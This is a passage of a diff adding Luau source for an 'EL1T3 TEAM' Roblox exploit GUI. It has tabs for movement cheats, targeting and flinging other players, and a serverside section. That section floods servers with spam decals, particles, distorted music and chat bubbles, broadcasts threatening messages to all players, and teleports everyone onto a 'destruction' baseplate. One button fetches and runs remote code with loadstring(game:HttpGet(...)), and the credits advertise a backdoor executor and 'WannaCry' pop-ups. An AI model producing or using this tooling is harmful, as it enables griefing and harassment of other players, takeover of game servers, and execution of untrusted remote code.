+		local pad = Instance.new("UIPadding")
+		pad.PaddingLeft, pad.Parent = UDim.new(0, 8), hdr
+		return hdr
+	end
+
+	local tabs = {"Credits", "Player", "Visuals", "World", "Animations", "Utility", "Protection", "Target", "Serverside"}
+	local pages = {}
+
+	for i, tabName in ipairs(tabs) do
+		local page = Instance.new("ScrollingFrame")
+		page.Name, page.Size, page.Position = tabName .. "Page", UDim2.new(1, -14, 1, -14), UDim2.new(0, 7, 0, 7)
+		page.BackgroundTransparency, page.ScrollBarThickness, page.ScrollBarImageColor3 = 1, 5, Color3.fromRGB(0, 255, 65)
+		page.Visible, page.ZIndex, page.Parent = (i == 1), 2, contentFrame
+		pages[tabName] = page
+
+		if tabName == "Credits" then
+			page.CanvasSize = UDim2.new(0, 0, 0, 420)
+			local releaseCard = Instance.new("Frame")
+			releaseCard.Name, releaseCard.Size, releaseCard.Position = "ReleaseCard", UDim2.new(1, -10, 0, 134), UDim2.new(0, 5, 0, 6)
+			releaseCard.BackgroundColor3, releaseCard.BackgroundTransparency, releaseCard.BorderSizePixel = Color3.fromRGB(6, 22, 9), 0.22, 0
+			releaseCard.Parent = page
+			safeCorner(releaseCard, UDim.new(0, 8)); safeStroke(releaseCard, Color3.fromRGB(0, 235, 55), 1.6)
+
+			local cardHeader = Instance.new("TextLabel")
+			cardHeader.Size, cardHeader.Position, cardHeader.BackgroundTransparency = UDim2.new(1, -24, 0, 24), UDim2.new(0, 12, 0, 10), 1
+			cardHeader.Text, cardHeader.TextColor3, cardHeader.Font, cardHeader.TextSize = "EL1T3 TEAM  //  V2 RELEASE & NO-HTTP EDITION", Color3.fromRGB(0, 255, 65), Enum.Font.Code, 14
+			cardHeader.TextXAlignment, cardHeader.Parent = Enum.TextXAlignment.Left, releaseCard
+
+			local dividerLine = Instance.new("Frame")
+			dividerLine.Size, dividerLine.Position = UDim2.new(1, -24, 0, 1), UDim2.new(0, 12, 0, 38)
+			dividerLine.BackgroundColor3, dividerLine.BorderSizePixel, dividerLine.Parent = Color3.fromRGB(20, 85, 32), 0, releaseCard
+
+			local creditsBody = Instance.new("TextLabel")
+			creditsBody.Size, creditsBody.Position, creditsBody.BackgroundTransparency = UDim2.new(1, -24, 0, 80), UDim2.new(0, 12, 0, 45), 1
+			creditsBody.Text, creditsBody.TextColor3, creditsBody.Font, creditsBody.TextSize = "Welcome to EL1T3 TEAM v2. Includes HD Admin SS, Habby Hub SS, Epic Backdoor SS Executor, chat bubbles, static green hint, WannaCry & Idiot pop-ups, and server controls.", Color3.fromRGB(235, 248, 238), Enum.Font.Gotham, 15
+			creditsBody.TextWrapped, creditsBody.TextXAlignment, creditsBody.TextYAlignment, creditsBody.Parent = true, Enum.TextXAlignment.Left, Enum.TextYAlignment.Top, releaseCard
+
+			for _, item in ipairs({
+				{"DiscordLinkCard", "EL1T3 Official Discord", DISCORD_LINK, 148, Color3.fromRGB(65, 225, 110)},
+				{"RobloxGroupCard", "Roblox Group", ROBLOX_GROUP_STATUS, 226, Color3.fromRGB(255, 215, 70)},
+				{"YouTubeLinkCard", "1x1x1x1 YouTube Channel", YOUTUBE_LINK, 304, Color3.fromRGB(65, 225, 110)},
+			}) do
+				local card = Instance.new("Frame")
+				card.Name, card.Size, card.Position = item[1], UDim2.new(1, -10, 0, 68), UDim2.new(0, 5, 0, item[4])
+				card.BackgroundColor3, card.BackgroundTransparency, card.Parent = Color3.fromRGB(6, 22, 9), 0.25, page
+				safeCorner(card, UDim.new(0, 8)); safeStroke(card, Color3.fromRGB(0, 235, 55), 1.6)
+				local t1 = Instance.new("TextLabel")
+				t1.Size, t1.Position, t1.BackgroundTransparency = UDim2.new(1, -24, 0, 24), UDim2.new(0, 12, 0, 10), 1
+				t1.Text, t1.TextColor3, t1.Font, t1.TextSize, t1.TextXAlignment, t1.Parent = item[2], Color3.fromRGB(240, 255, 244), Enum.Font.GothamBold, 15, Enum.TextXAlignment.Left, card
+				local t2 = Instance.new("TextLabel")
+				t2.Size, t2.Position, t2.BackgroundTransparency = UDim2.new(1, -24, 0, 22), UDim2.new(0, 12, 0, 36), 1
+				t2.Text, t2.TextColor3, t2.Font, t2.TextSize, t2.TextXAlignment, t2.Parent = item[3], item[5], Enum.Font.Code, 14, Enum.TextXAlignment.Left, card
+			end
+
+		elseif tabName == "Player" then
+			page.CanvasSize = UDim2.new(0, 0, 0, 360)
+			addSliderRow(page, "Walk speed", 16, 200, 16, 4, function(v)
+				states.customWalkSpeed = v; local _, h = getCharacter(contextPlayer); if h then h.WalkSpeed = v end
+			end)
+			addSliderRow(page, "Jump power", 50, 250, 50, 44, function(v)
+				states.customJumpPower = v; local _, h = getCharacter(contextPlayer); if h then h.UseJumpPower, h.JumpPower = true, v end
+			end)
+			addToggleRow(page, "No-clip", 84, false, function(on)
+				states.noClip = on; if not on and not states.flying then setCharacterCollisions(getCharacter(contextPlayer), true) end
+			end)
+			addToggleRow(page, "Infinite jump", 122, false, function(on) states.infJump = on end)
+			addToggleRow(page, "Slow falling", 160, false, function(on) states.slowFall = on end)
+			addToggleRow(page, "Climb walls", 198, false, function(on) states.climbWalls = on end)
+			addToggleRow(page, "Click teleport", 236, false, function(on) states.clickTp = on end)
+			addToggleRow(page, "Anchor your character", 274, false, function(on)
+				states.anchored = on; local _, _, hrp = getCharacter(contextPlayer); if hrp then hrp.Anchored = on end
+			end)
+			addActionRow(page, "Reset your character", 314, function()
+				local _, h = getCharacter(contextPlayer); if h then h.Health = 0 end
+			end)
+
+		elseif tabName == "Target" then
+			page.CanvasSize = UDim2.new(0, 0, 0, 520)
+			local targetBtn
+			local function refreshTargetBtn()
+				targetBtn.Text = targetActionState.selectedPlayer and ("Target: " .. targetActionState.selectedPlayer.Name .. " (click -> Next)") or "Target: None (click -> Select)"
+			end
+			targetBtn = addActionRow(page, "Target: None (click -> Select)", 4, function()
+				targetActionState.selectedPlayer = cycleNextPlayer(targetActionState.selectedPlayer, localOwner); refreshTargetBtn()
+			end)
+			_G.updateTargetTabUi = refreshTargetBtn
+			addActionRow(page, "Pick target by click", 42, function() targetActionState.pickMode, targetBtn.Text = true, "Click a player in game..." end)
+			addActionRow(page, "Teleport to target", 80, function()
+				local tHrp = targetActionState.selectedPlayer and targetActionState.selectedPlayer.Character and targetActionState.selectedPlayer.Character:FindFirstChild("HumanoidRootPart")
+				local _, _, myHrp = getCharacter(localOwner)
+				if tHrp and myHrp then myHrp.CFrame = tHrp.CFrame * CFrame.new(0, 0, -4) end
+			end)
+			addToggleRow(page, "Sit on head", 118, false, function(on) targetActionState.sitOnHead = on end)
+			addToggleRow(page, "Stand behind target", 156, false, function(on) targetActionState.standBehind = on end)
+			addToggleRow(page, "Chase target", 194, false, function(on) targetActionState.chaseTarget = on end)
+			addToggleRow(page, "Orbit / fly around target", 232, false, function(on) targetActionState.orbitTarget = on end)
+			addToggleRow(page, "Fling target", 270, false, function(on)
+				targetActionState.flingTarget = on; flingTargetLoopToken += 1; if on then startFlingTargetLoop(localOwner) end
+			end)
+			addToggleRow(page, "Copy what target says", 308, false, function(on) targetActionState.copyTargetChat = on end)
+			addSliderRow(page, "Target orbit radius", 2, 40, targetActionState.orbitRadius, 348, function(v) targetActionState.orbitRadius = v end)
+			addSliderRow(page, "Target orbit height", -15, 25, targetActionState.orbitHeight, 388, function(v) targetActionState.orbitHeight = v end)
+			addSliderRow(page, "Target orbit speed", 1, 15, targetActionState.orbitSpeed, 428, function(v) targetActionState.orbitSpeed = v end)
+			addSliderRow(page, "Chase speed", 10, 120, targetActionState.chaseSpeed, 468, function(v) targetActionState.chaseSpeed = v end)
+
+		elseif tabName == "Visuals" then
+			page.CanvasSize = UDim2.new(0, 0, 0, 320)
+			addSliderRow(page, "Field Of View", 40, 120, visualState.fov, 4, function(v)
+				visualState.fov = v; pcall(function() if workspace.CurrentCamera then workspace.CurrentCamera.FieldOfView = v end end)
+			end)
+			addToggleRow(page, "Infinite zoom", 44, false, function(on)
+				visualState.infZoom = on; pcall(function() local plr = contextPlayer or player; if plr then plr.CameraMaxZoomDistance = on and 1e6 or 128 end end)
+			end)
+			addToggleRow(page, "Highlight players", 82, false, function(on) visualState.highlightPlayers = on; setPlayerHighlightsEnabled(on, contextPlayer) end)
+			addToggleRow(page, "Camera lock", 120, false, function(on) visualState.cameraLock = on end)
+			addToggleRow(page, "Fullbright", 158, false, function(on) visualState.fullbright = on; setFullbrightEnabled(on) end)
+			addToggleRow(page, "John Doe Fling", 196, false, function(on) visualState.johnDoeFling, states.touchFling = on, on end)
+			addToggleRow(page, "First person unlock", 234, false, function(on)
+				visualState.firstPersonUnlock = on
+				pcall(function() local plr = contextPlayer or player; if plr then plr.CameraMode, plr.CameraMinZoomDistance = Enum.CameraMode.Classic, 0.5 end end)
+			end)
+
+		elseif tabName == "World" then
+			page.CanvasSize = UDim2.new(0, 0, 0, 440)
+			addActionRow(page, "Low gravity", 4, function() workspace.Gravity = 45 end)
+			addActionRow(page, "High gravity", 42, function() workspace.Gravity = 320 end)
+			addActionRow(page, "Regular gravity", 80, function() workspace.Gravity = 196.2 end)
+			clickOrbitToggleBtn = addToggleRow(page, "Orbit FE parts (On/Off pause)", 118, false, setClickOrbitUi)
+			addSliderRow(page, "Orbit radius", 3, 45, worldState.radius, 156, function(v) worldState.radius = v end)
+			addSliderRow(page, "Orbit height", -15, 25, worldState.height, 196, function(v) worldState.height = v end)
+			addSliderRow(page, "Orbit speed", 1, 15, worldState.speed, 236, function(v) worldState.speed = v end)
+			local targetStatusBtn
+			local function refreshWorldTargetBtn()
+				targetStatusBtn.Text = (worldState.orbitTargetMode == "Target" and worldState.targetPlayer)
+					and ("Orbit target: " .. worldState.targetPlayer.Name .. " (click -> Self)") or "Orbit target: Self (click -> Target)"
+			end
+			targetStatusBtn = addActionRow(page, "Orbit target: Self (click -> Target)", 276, function()
+				if worldState.orbitTargetMode == "Self" then cycleNextOrbitPlayer(contextPlayer)
+				else worldState.orbitTargetMode = "Self"; for _, d in pairs(orbitedParts) do d.frozenPos, d.frozenCFrame = nil, nil end end
+				refreshWorldTargetBtn()
+			end)
+			_G.updateWorldTargetUi = refreshWorldTargetBtn
+			addActionRow(page, "Pick target player by click", 314, function() worldState.pickTargetMode, targetStatusBtn.Text = true, "Click on another player in game..." end)
+			addActionRow(page, "Next target player", 352, function() cycleNextOrbitPlayer(contextPlayer); refreshWorldTargetBtn() end)
+			addActionRow(page, "Clear all orbit parts", 390, clearAllOrbits)
+
+		elseif tabName == "Animations" then
+			page.CanvasSize = UDim2.new(0, 0, 0, 120)
+			local animInfo = Instance.new("TextLabel")
+			animInfo.Size, animInfo.Position, animInfo.BackgroundTransparency = UDim2.new(1, -10, 0, 32), UDim2.new(0, 5, 0, 4), 1
+			animInfo.Text, animInfo.TextColor3, animInfo.Font, animInfo.TextSize, animInfo.TextXAlignment, animInfo.Parent = "[ EL1T3 TEAM - R6 ANIMATIONS (NO HTTP) ]", Color3.fromRGB(0, 255, 65), Enum.Font.Code, 17, Enum.TextXAlignment.Left, page
+			addActionRow(page, "Steve Reanimation (Local)", 42, function()
+				if not IS_CLIENT then
+					warn("[EL1T3 Reanim] Local-only action; requires client context (IS_CLIENT).")
+					return
+				end
+				local _, hum = getCharacter(player or findInvokerPlayer())
+				if hum then pcall(function() hum.Sit = false; hum.PlatformStand = false end) end
+				pcall(function() loadstring(game:HttpGet("https://raw.githubusercontent.com/STEVE-916-create/Uhhhhhh/main/source/reanim.lua"))() end)
+			end)
+
+		elseif tabName == "Utility" then
+			page.CanvasSize = UDim2.new(0, 0, 0, 340)
+			addActionRow(page, "Rejoin", 4, function() pcall(function() if contextPlayer then TeleportService:TeleportToPlaceInstance(game.PlaceId, game.JobId, contextPlayer) end end) end)
+			addActionRow(page, "Switch servers (No HTTP)", 42, function() pcall(function() if contextPlayer then TeleportService:Teleport(game.PlaceId, contextPlayer) end end) end)
+			addToggleRow(page, "Anti AFK kick", 80, false, function(on) states.antiAfk = on end)
+			addToggleRow(page, "Auto click", 118, false, function(on) states.autoClick = on end)
+			addActionRow(page, "Fly GUI", 156, openFlyGui)
+			addActionRow(page, "Touch fling", 194, openTouchFlingGui)
+
+		elseif tabName == "Protection" then
+			page.CanvasSize = UDim2.new(0, 0, 0, 260)
+			local protInfo = Instance.new("TextLabel")
+			protInfo.Size, protInfo.Position, protInfo.BackgroundTransparency = UDim2.new(1, -10, 0, 28), UDim2.new(0, 5, 0, 4), 1
+			protInfo.Text, protInfo.TextColor3, protInfo.Font, protInfo.TextSize, protInfo.TextXAlignment, protInfo.Parent = "[ EL1T3 PROTECTION - LOCAL GUARD (" .. ownerTag .. ") ]", Color3.fromRGB(0, 255, 65), Enum.Font.Code, 15, Enum.TextXAlignment.Left, page
+			addToggleRow(page, "Anti fling", 36, false, function(on) protectionState.antiFling = on end)
+			addToggleRow(page, "Anti velocity spike", 74, false, function(on) protectionState.antiVelocitySpike = on end)
+			addToggleRow(page, "Anti ragdoll & unanchor guard", 112, false, function(on) protectionState.antiRagdoll = on end)
+			addToggleRow(page, "Speed & jump guard", 150, false, function(on) protectionState.speedJumpGuard = on end)
+			addActionRow(page, "Safe teleport upward (emergency)", 190, function()
+				local _, _, hrp = getCharacter(localOwner)
+				if hrp then
+					pcall(function()
+						hrp.AssemblyLinearVelocity, hrp.AssemblyAngularVelocity, hrp.Anchored = Vector3.zero, Vector3.zero, false
+						hrp.CFrame = hrp.CFrame + Vector3.new(0, 18, 0)
+					end)
+				end
+			end)
+
+		elseif tabName == "Serverside" then
+			local y = 4
+			local ssInfo = Instance.new("TextLabel")
+			ssInfo.Size, ssInfo.Position, ssInfo.BackgroundTransparency = UDim2.new(1, -10, 0, 52), UDim2.new(0, 5, 0, y), 1
+			ssInfo.Text = "Target player: " .. ownerTag .. ". GUI is shown only to invoker; server changes affect everyone."
+			ssInfo.TextColor3, ssInfo.TextStrokeColor3, ssInfo.TextStrokeTransparency = Color3.fromRGB(220, 255, 220), Color3.fromRGB(0, 0, 0), 0.25
+			ssInfo.Font, ssInfo.TextSize, ssInfo.TextWrapped, ssInfo.TextXAlignment, ssInfo.Parent = Enum.Font.Code, 14, true, Enum.TextXAlignment.Left, page
+			y += 58
+
+			local activeSsSound, baseSoundVolume, distortMode = nil, 10, "none"
+			local setDistortUi, setDistortX2Ui
+
+			local function applySoundDistortionToSound(snd)
+				if not (snd and snd:IsA("Sound")) then return end
+				pcall(function()
+					for _, child in ipairs(snd:GetChildren()) do
+						if child.Name == "EL1T3_DistortEffect" or child.Name == "EL1T3_DistortEq" then child:Destroy() end
+					end
+					if distortMode == "heavy" then
+						snd.Volume = math.clamp(baseSoundVolume, 8, 10)
+						local dist = Instance.new("DistortionSoundEffect"); dist.Name, dist.Level, dist.Priority, dist.Parent = "EL1T3_DistortEffect", 0.9, 10, snd
+						local eq = Instance.new("EqualizerSoundEffect"); eq.Name, eq.HighGain, eq.MidGain, eq.LowGain, eq.Priority, eq.Parent = "EL1T3_DistortEq", 8, 10, 10, 9, snd
+					elseif distortMode == "x2" then
+						snd.Volume = math.clamp(math.max(baseSoundVolume * 0.65, 5), 1, 6.5)
+						local dist = Instance.new("DistortionSoundEffect"); dist.Name, dist.Level, dist.Priority, dist.Parent = "EL1T3_DistortEffect", 0.42, 10, snd
+						local eq = Instance.new("EqualizerSoundEffect"); eq.Name, eq.HighGain, eq.MidGain, eq.LowGain, eq.Priority, eq.Parent = "EL1T3_DistortEq", -2, 3.5, 4.5, 9, snd
+					else
+						snd.Volume = baseSoundVolume
+					end
+				end)
+			end
+
+			local function stopSsMusic()
+				pcall(function()
+					if activeSsSound then activeSsSound:Stop(); activeSsSound:Destroy(); activeSsSound = nil end
+					for _, c in ipairs(workspace:GetChildren()) do if c:IsA("Sound") and c.Name == "EL1T3_SS_MUSIC" then c:Stop(); c:Destroy() end end
+				end)
+			end
+
+			local function refreshAllActiveSoundsDistortion()
+				pcall(function()
+					if activeSsSound and activeSsSound.Parent then applySoundDistortionToSound(activeSsSound) end
+					for _, c in ipairs(workspace:GetChildren()) do if c:IsA("Sound") and c.Name == "EL1T3_SS_MUSIC" then applySoundDistortionToSound(c) end end
+				end)
+			end
+
+			local function playSsMusic(id, vol, spd)
+				local normalized = normalizeAssetId(id); if not normalized then return end
+				baseSoundVolume = vol or 10
+				stopSsMusic()
+				pcall(function()
+					local s = Instance.new("Sound")
+					s.Name, s.SoundId, s.Volume, s.PlaybackSpeed, s.Looped, s.Parent = "EL1T3_SS_MUSIC", normalized, baseSoundVolume, spd or 1, true, workspace
+					applySoundDistortionToSound(s); s:Play(); activeSsSound = s
+				end)
+			end
+
+			local function applySky(tex, name, fallbackTex)
+				local resolvedTex = normalizeAssetId(tex) or tex
+				local resolvedFallback = fallbackTex and (normalizeAssetId(fallbackTex) or fallbackTex) or resolvedTex
+				pcall(function()
+					for _, v in ipairs(Lighting:GetChildren()) do if v:IsA("Sky") then v:Destroy() end end
+					local sky = Instance.new("Sky")
+					sky.Name = name or "EL1T3_Sky"
+					sky.SkyboxBk, sky.SkyboxDn, sky.SkyboxFt = resolvedTex, resolvedTex, resolvedTex
+					sky.SkyboxLf, sky.SkyboxRt, sky.SkyboxUp = resolvedTex, resolvedTex, resolvedTex
+					sky.SunTextureId, sky.MoonTextureId, sky.Parent = resolvedTex, resolvedFallback, Lighting
+				end)
+			end
+
+			local function isBoardPartOrDescendant(obj)
+				local cur = obj
+				while cur and cur ~= workspace do
+					if cur.Name == "EL1T3_Spawn_Billboard" or cur.Name == "EL1T3_BillboardGui" then return true end
+					cur = cur.Parent
+				end
+				return false
+			end
+
+			local function spamDecals(tex, tag, secondaryTex)
+				local resolvedTex = normalizeAssetId(tex) or tex
+				local resolvedSecondary = secondaryTex and (normalizeAssetId(secondaryTex) or secondaryTex) or nil
+				local decalTag = tag or "EL1T3_SPAM_DECAL"
+				pcall(function()
+					for _, obj in ipairs(workspace:GetDescendants()) do
+						if obj:IsA("BasePart") and not obj:IsA("Terrain") and not isBoardPartOrDescendant(obj) then
+							for _, face in ipairs(Enum.NormalId:GetEnumItems()) do
+								local n = decalTag .. "_" .. face.Name
+								local existing = obj:FindFirstChild(n)
+								if existing and existing:IsA("Decal") then existing.Texture = resolvedTex
+								else local d = Instance.new("Decal"); d.Name, d.Texture, d.Face, d.Parent = n, resolvedTex, face, obj end
+								if resolvedSecondary then
+									local altN = decalTag .. "_ALT_" .. face.Name
+									local existingAlt = obj:FindFirstChild(altN)
+									if existingAlt and existingAlt:IsA("Decal") then existingAlt.Texture = resolvedSecondary
+									else local d2 = Instance.new("Decal"); d2.Name, d2.Texture, d2.Face, d2.Parent = altN, resolvedSecondary, face, obj end
+								end
+							end
+						end
+					end
+				end)
+			end
+
+			local function configureEmitter(pe, tex)
+				pe.Name = "EL1T3_SPAM_PARTICLE"
+				pe.Texture = tex
+				pe.Color = ColorSequence.new({
+					ColorSequenceKeypoint.new(0, Color3.fromRGB(0, 255, 65)),
+					ColorSequenceKeypoint.new(0.5, Color3.fromRGB(160, 255, 175)),
+					ColorSequenceKeypoint.new(1, Color3.fromRGB(0, 200, 45))
+				})
+				pe.Size = NumberSequence.new({ NumberSequenceKeypoint.new(0, 1.5), NumberSequenceKeypoint.new(0.5, 3.2), NumberSequenceKeypoint.new(1, 0.8) })
+				pe.Transparency = NumberSequence.new({ NumberSequenceKeypoint.new(0, 0.1), NumberSequenceKeypoint.new(0.8, 0.35), NumberSequenceKeypoint.new(1, 1) })
+				pe.Lifetime = NumberRange.new(1.5, 3.5)
+				pe.Rate = 28
+				pe.Speed = NumberRange.new(6, 18)
+				pe.SpreadAngle = Vector2.new(180, 180)
+				pe.RotSpeed = NumberRange.new(-120, 120)
+				pe.Rotation = NumberRange.new(0, 360)
+				pe.LightEmission = 0.35
+			end
+
+			local function spamParticles(tex)
+				local resolvedTex = normalizeAssetId(tex or PARTICLE_ID) or PARTICLE_ID
+				pcall(function()
+					for _, obj in ipairs(workspace:GetDescendants()) do
+						if obj:IsA("BasePart") and not obj:IsA("Terrain") and not isBoardPartOrDescendant(obj) then
+							local pe = obj:FindFirstChild("EL1T3_SPAM_PARTICLE")
+							if not (pe and pe:IsA("ParticleEmitter")) then
+								if pe then pe:Destroy() end
+								pe = Instance.new("ParticleEmitter"); pe.Parent = obj
+							end
+							configureEmitter(pe, resolvedTex)
+						end
+					end
+					for _, plr in ipairs(Players:GetPlayers()) do
+						local char = plr.Character
+						if char then
+							for _, part in ipairs(char:GetDescendants()) do
+								if part:IsA("BasePart") then
+									local pe = part:FindFirstChild("EL1T3_SPAM_PARTICLE")
+									if not (pe and pe:IsA("ParticleEmitter")) then
+										if pe then pe:Destroy() end
+										pe = Instance.new("ParticleEmitter"); pe.Parent = part
+									end
+									configureEmitter(pe, resolvedTex)
+								end
+							end
+						end
+					end
+				end)
+			end
+
+			local function cleanSpamParticles()
+				pcall(function()
+					for _, d in ipairs(game:GetDescendants()) do
+						if d:IsA("ParticleEmitter") and (d.Name == "EL1T3_SPAM_PARTICLE" or d.Texture == PARTICLE_ID or d.Texture == DECAL_ID) then d:Destroy() end
+					end
+				end)
+			end
+
+			local chatAllRunning, chatAllToken = false, 0
+			local MAX_HEAD_BUBBLES = 6
+
+			local function clearHeadBubbles()
+				pcall(function()
+					for _, plr in ipairs(Players:GetPlayers()) do
+						local head = plr.Character and plr.Character:FindFirstChild("Head")
+						if head then
+							for _, child in ipairs(head:GetChildren()) do
+								if child.Name == "EL1T3_HeadChatBubble" then child:Destroy() end
+							end
+						end
+					end
+				end)
+			end
+
+			local function spawnHeadBubbleOnPlayer(plr, msgText)
+				pcall(function()
+					local char = plr and plr.Character
+					local head = char and (char:FindFirstChild("Head") or char:FindFirstChild("HumanoidRootPart"))
+					if not head then return end
+					local bubbles = {}
+					for _, child in ipairs(head:GetChildren()) do
+						if child.Name == "EL1T3_HeadChatBubble" then table.insert(bubbles, child) end
+					end
+					table.sort(bubbles, function(a, b) return (a:GetAttribute("BubbleIndex") or 0) < (b:GetAttribute("BubbleIndex") or 0) end)
+					while #bubbles >= MAX_HEAD_BUBBLES do
+						local oldest = table.remove(bubbles, 1)
+						if oldest then oldest:Destroy() end
+					end
+					local nextIdx = (#bubbles > 0 and ((bubbles[#bubbles]:GetAttribute("BubbleIndex") or 0) + 1)) or 1
+					local bb = Instance.new("BillboardGui")
+					bb.Name, bb.Adornee, bb.Size = "EL1T3_HeadChatBubble", head, UDim2.new(0, 310, 0, 44)
+					bb.StudsOffset, bb.AlwaysOnTop, bb.MaxDistance, bb.Parent = Vector3.new(0, 2.8 + (#bubbles * 1.15), 0), true, 250, head
+					bb:SetAttribute("BubbleIndex", nextIdx)
+					local pill = Instance.new("Frame")
+					pill.Name, pill.AnchorPoint, pill.Position, pill.Size = "BubblePill", Vector2.new(0.5, 0.5), UDim2.new(0.5, 0, 0.5, 0), UDim2.new(0.95, 0, 0.85, 0)
+					pill.BackgroundColor3, pill.BackgroundTransparency, pill.BorderSizePixel, pill.Parent = Color3.fromRGB(14, 56, 22), 0.06, 0, bb
+					safeCorner(pill, UDim.new(1, 0)); safeStroke(pill, Color3.fromRGB(0, 255, 65), 1.5)
+					local lbl = Instance.new("TextLabel")
+					lbl.Size, lbl.Position, lbl.BackgroundTransparency = UDim2.new(1, -16, 1, -6), UDim2.new(0, 8, 0, 3), 1
+					lbl.Text, lbl.TextColor3, lbl.TextStrokeColor3, lbl.TextStrokeTransparency = msgText, Color3.fromRGB(115, 255, 135), Color3.fromRGB(0, 0, 0), 0.2
+					lbl.Font, lbl.TextScaled, lbl.TextWrapped, lbl.Parent = Enum.Font.GothamBold, true, true, pill
+					for idx, existingBb in ipairs(bubbles) do existingBb.StudsOffset = Vector3.new(0, 2.8 + ((idx - 1) * 1.15), 0) end
+				end)
+			end
+
+			local function toggleChatAll()
+				chatAllRunning = not chatAllRunning
+				chatAllToken += 1
+				local curTok = chatAllToken
+				if not chatAllRunning then clearHeadBubbles(); return end
+				task.spawn(function()
+					while chatAllRunning and chatAllToken == curTok do
+						for _, plr in ipairs(Players:GetPlayers()) do
+							if not chatAllRunning or chatAllToken ~= curTok then break end
+							spawnHeadBubbleOnPlayer(plr, DEFAULT_SPAM_MSG)
+						end
+						pcall(function()
+							if TextChatService.ChatVersion == Enum.ChatVersion.TextChatService then
+								local rbxGen = TextChatService:FindFirstChild("TextChannels") and TextChatService.TextChannels:FindFirstChild("RBXGeneral")
+								if rbxGen and rbxGen:IsA("TextChannel") then
+									pcall(function() rbxGen:DisplaySystemMessage("<font color='#00FF41'><b>" .. DEFAULT_SPAM_MSG .. "</b></font>") end)
+								end
+							end
+						end)
+						task.wait(0.55)
+					end
+				end)
+			end
+
+			local function cleanChatSpam() chatAllRunning = false; chatAllToken += 1; clearHeadBubbles() end
+
+			local function getBroadcastGuis()
+				local out = {}
+				if isRunningOnServerContext(contextPlayer) then
+					for _, plr in ipairs(Players:GetPlayers()) do
+						local pg = plr:FindFirstChildOfClass("PlayerGui")
+						if pg then table.insert(out, pg) end
+					end
+					if #out > 0 then return out end
+				end
+				local pg = contextPlayer and contextPlayer:FindFirstChildOfClass("PlayerGui")
+				return pg and {pg} or {contextRoot}
+			end
+
+			local hintToken = 0
+			local function clearAnimatedHints()
+				for _, c in ipairs(getBroadcastGuis()) do
+					pcall(function() for _, ch in ipairs(c:GetChildren()) do if ch.Name == "EL1T3_HINT_BAR" then ch:Destroy() end end end)
+				end
+			end
+			local function clearStaticHint()
+				for _, c in ipairs(getBroadcastGuis()) do
+					pcall(function() for _, ch in ipairs(c:GetChildren()) do if ch.Name == "EL1T3_STATIC_HINT_BAR" then ch:Destroy() end end end)
+				end
+			end
+			local function clearAllHints() hintToken += 1; clearAnimatedHints(); clearStaticHint() end
+
+			local function showStaticGreenHint()
+				clearStaticHint()
+				for _, c in ipairs(getBroadcastGuis()) do
+					pcall(function()
+						local sg = Instance.new("ScreenGui")
+						sg.Name, sg.DisplayOrder, sg.ResetOnSpawn, sg.IgnoreGuiInset, sg.Parent = "EL1T3_STATIC_HINT_BAR", 510, false, true, c
+						local bar = Instance.new("Frame")
+						bar.Size, bar.Position, bar.BackgroundColor3, bar.BackgroundTransparency, bar.BorderSizePixel, bar.Parent = UDim2.new(1, 0, 0, 38), UDim2.new(0, 0, 0, 38), Color3.fromRGB(0, 26, 8), 0.05, 0, sg
+						safeStroke(bar, Color3.fromRGB(0, 255, 65), 1.5)
+						local lbl = Instance.new("TextLabel")
+						lbl.Size, lbl.Position, lbl.BackgroundTransparency = UDim2.new(1, -24, 1, -4), UDim2.new(0, 12, 0, 2), 1
+						lbl.Text, lbl.TextColor3, lbl.TextStrokeColor3, lbl.TextStrokeTransparency = STATIC_HINT_MSG, Color3.fromRGB(0, 255, 65), Color3.fromRGB(0, 0, 0), 0
+						lbl.Font, lbl.TextScaled, lbl.Parent = Enum.Font.Code, true, bar
+					end)
+				end
+			end
+
+			local function runHintSequence()
+				hintToken += 1
+				local tok = hintToken
+				task.spawn(function()
+					for idx, msg in ipairs({"Team EL1T3 are back", "Join " .. DISCORD_LINK .. " now or you will got stroke tonight", "1x1x1x1 gonna destroy this server"}) do
+						if hintToken ~= tok then return end
+						clearAnimatedHints()
+						local lbls = {}
+						for _, c in ipairs(getBroadcastGuis()) do
+							pcall(function()
+								local sg = Instance.new("ScreenGui"); sg.Name, sg.DisplayOrder, sg.ResetOnSpawn, sg.IgnoreGuiInset, sg.Parent = "EL1T3_HINT_BAR", 500, false, true, c
+								local bar = Instance.new("Frame"); bar.Size, bar.BackgroundColor3, bar.BackgroundTransparency, bar.Parent = UDim2.new(1, 0, 0, 34), Color3.fromRGB(0, 0, 0), 0.05, sg
+								local lbl = Instance.new("TextLabel"); lbl.Size, lbl.BackgroundTransparency, lbl.Text = UDim2.new(1, -24, 1, 0), 1, ""
+								lbl.TextColor3, lbl.TextStrokeColor3, lbl.TextStrokeTransparency, lbl.Font, lbl.TextScaled, lbl.Parent = Color3.fromRGB(0, 255, 65), Color3.fromRGB(0, 0, 0), 0, Enum.Font.Code, true, bar
+								table.insert(lbls, lbl)
+							end)
+						end
+						for i = 1, #msg do
+							if hintToken ~= tok then clearAnimatedHints(); return end
+							local sub = msg:sub(1, i)
+							for _, l in ipairs(lbls) do if l.Parent then l.Text = sub end end
+							task.wait(0.055)
+						end
+						task.wait(2.2); clearAnimatedHints()
+						if idx < 3 then task.wait(0.65) end
+					end
+				end)
+			end
+
+			local levitateConn
+			local function buildDestructionSpawnAndBanner()
+				pcall(function()
+					if levitateConn then levitateConn:Disconnect(); levitateConn = nil end
+					local oldCubes = workspace:FindFirstChild("EL1T3_Mini_1X_Cubes"); if oldCubes then oldCubes:Destroy() end
+					local base = Instance.new("Part")
+					base.Name, base.Size, base.Position = "EL1T3_Destruction_Baseplate", Vector3.new(2048, 1, 2048), Vector3.new(0, 0, 0)
+					base.Anchored, base.Material, base.Color, base.Parent = true, Enum.Material.SmoothPlastic, Color3.fromRGB(16, 16, 16), workspace
+					local spawn = Instance.new("SpawnLocation")
+					spawn.Name, spawn.Size, spawn.Position = "EL1T3_Destruction_Spawn", Vector3.new(12, 1, 12), Vector3.new(0, 1, 0)
+					spawn.Anchored, spawn.Neutral, spawn.Parent = true, true, workspace
+					for _, plr in ipairs(Players:GetPlayers()) do
+						local hrp = plr.Character and plr.Character:FindFirstChild("HumanoidRootPart")
+						if hrp then hrp.CFrame = CFrame.new(math.random(-6, 6), 4.5, math.random(4, 10)) end
+					end
+					local board = Instance.new("Part")
+					board.Name, board.Size, board.Position = "EL1T3_Spawn_Billboard", Vector3.new(44, 14, 1.5), Vector3.new(0, 8.5, -18)
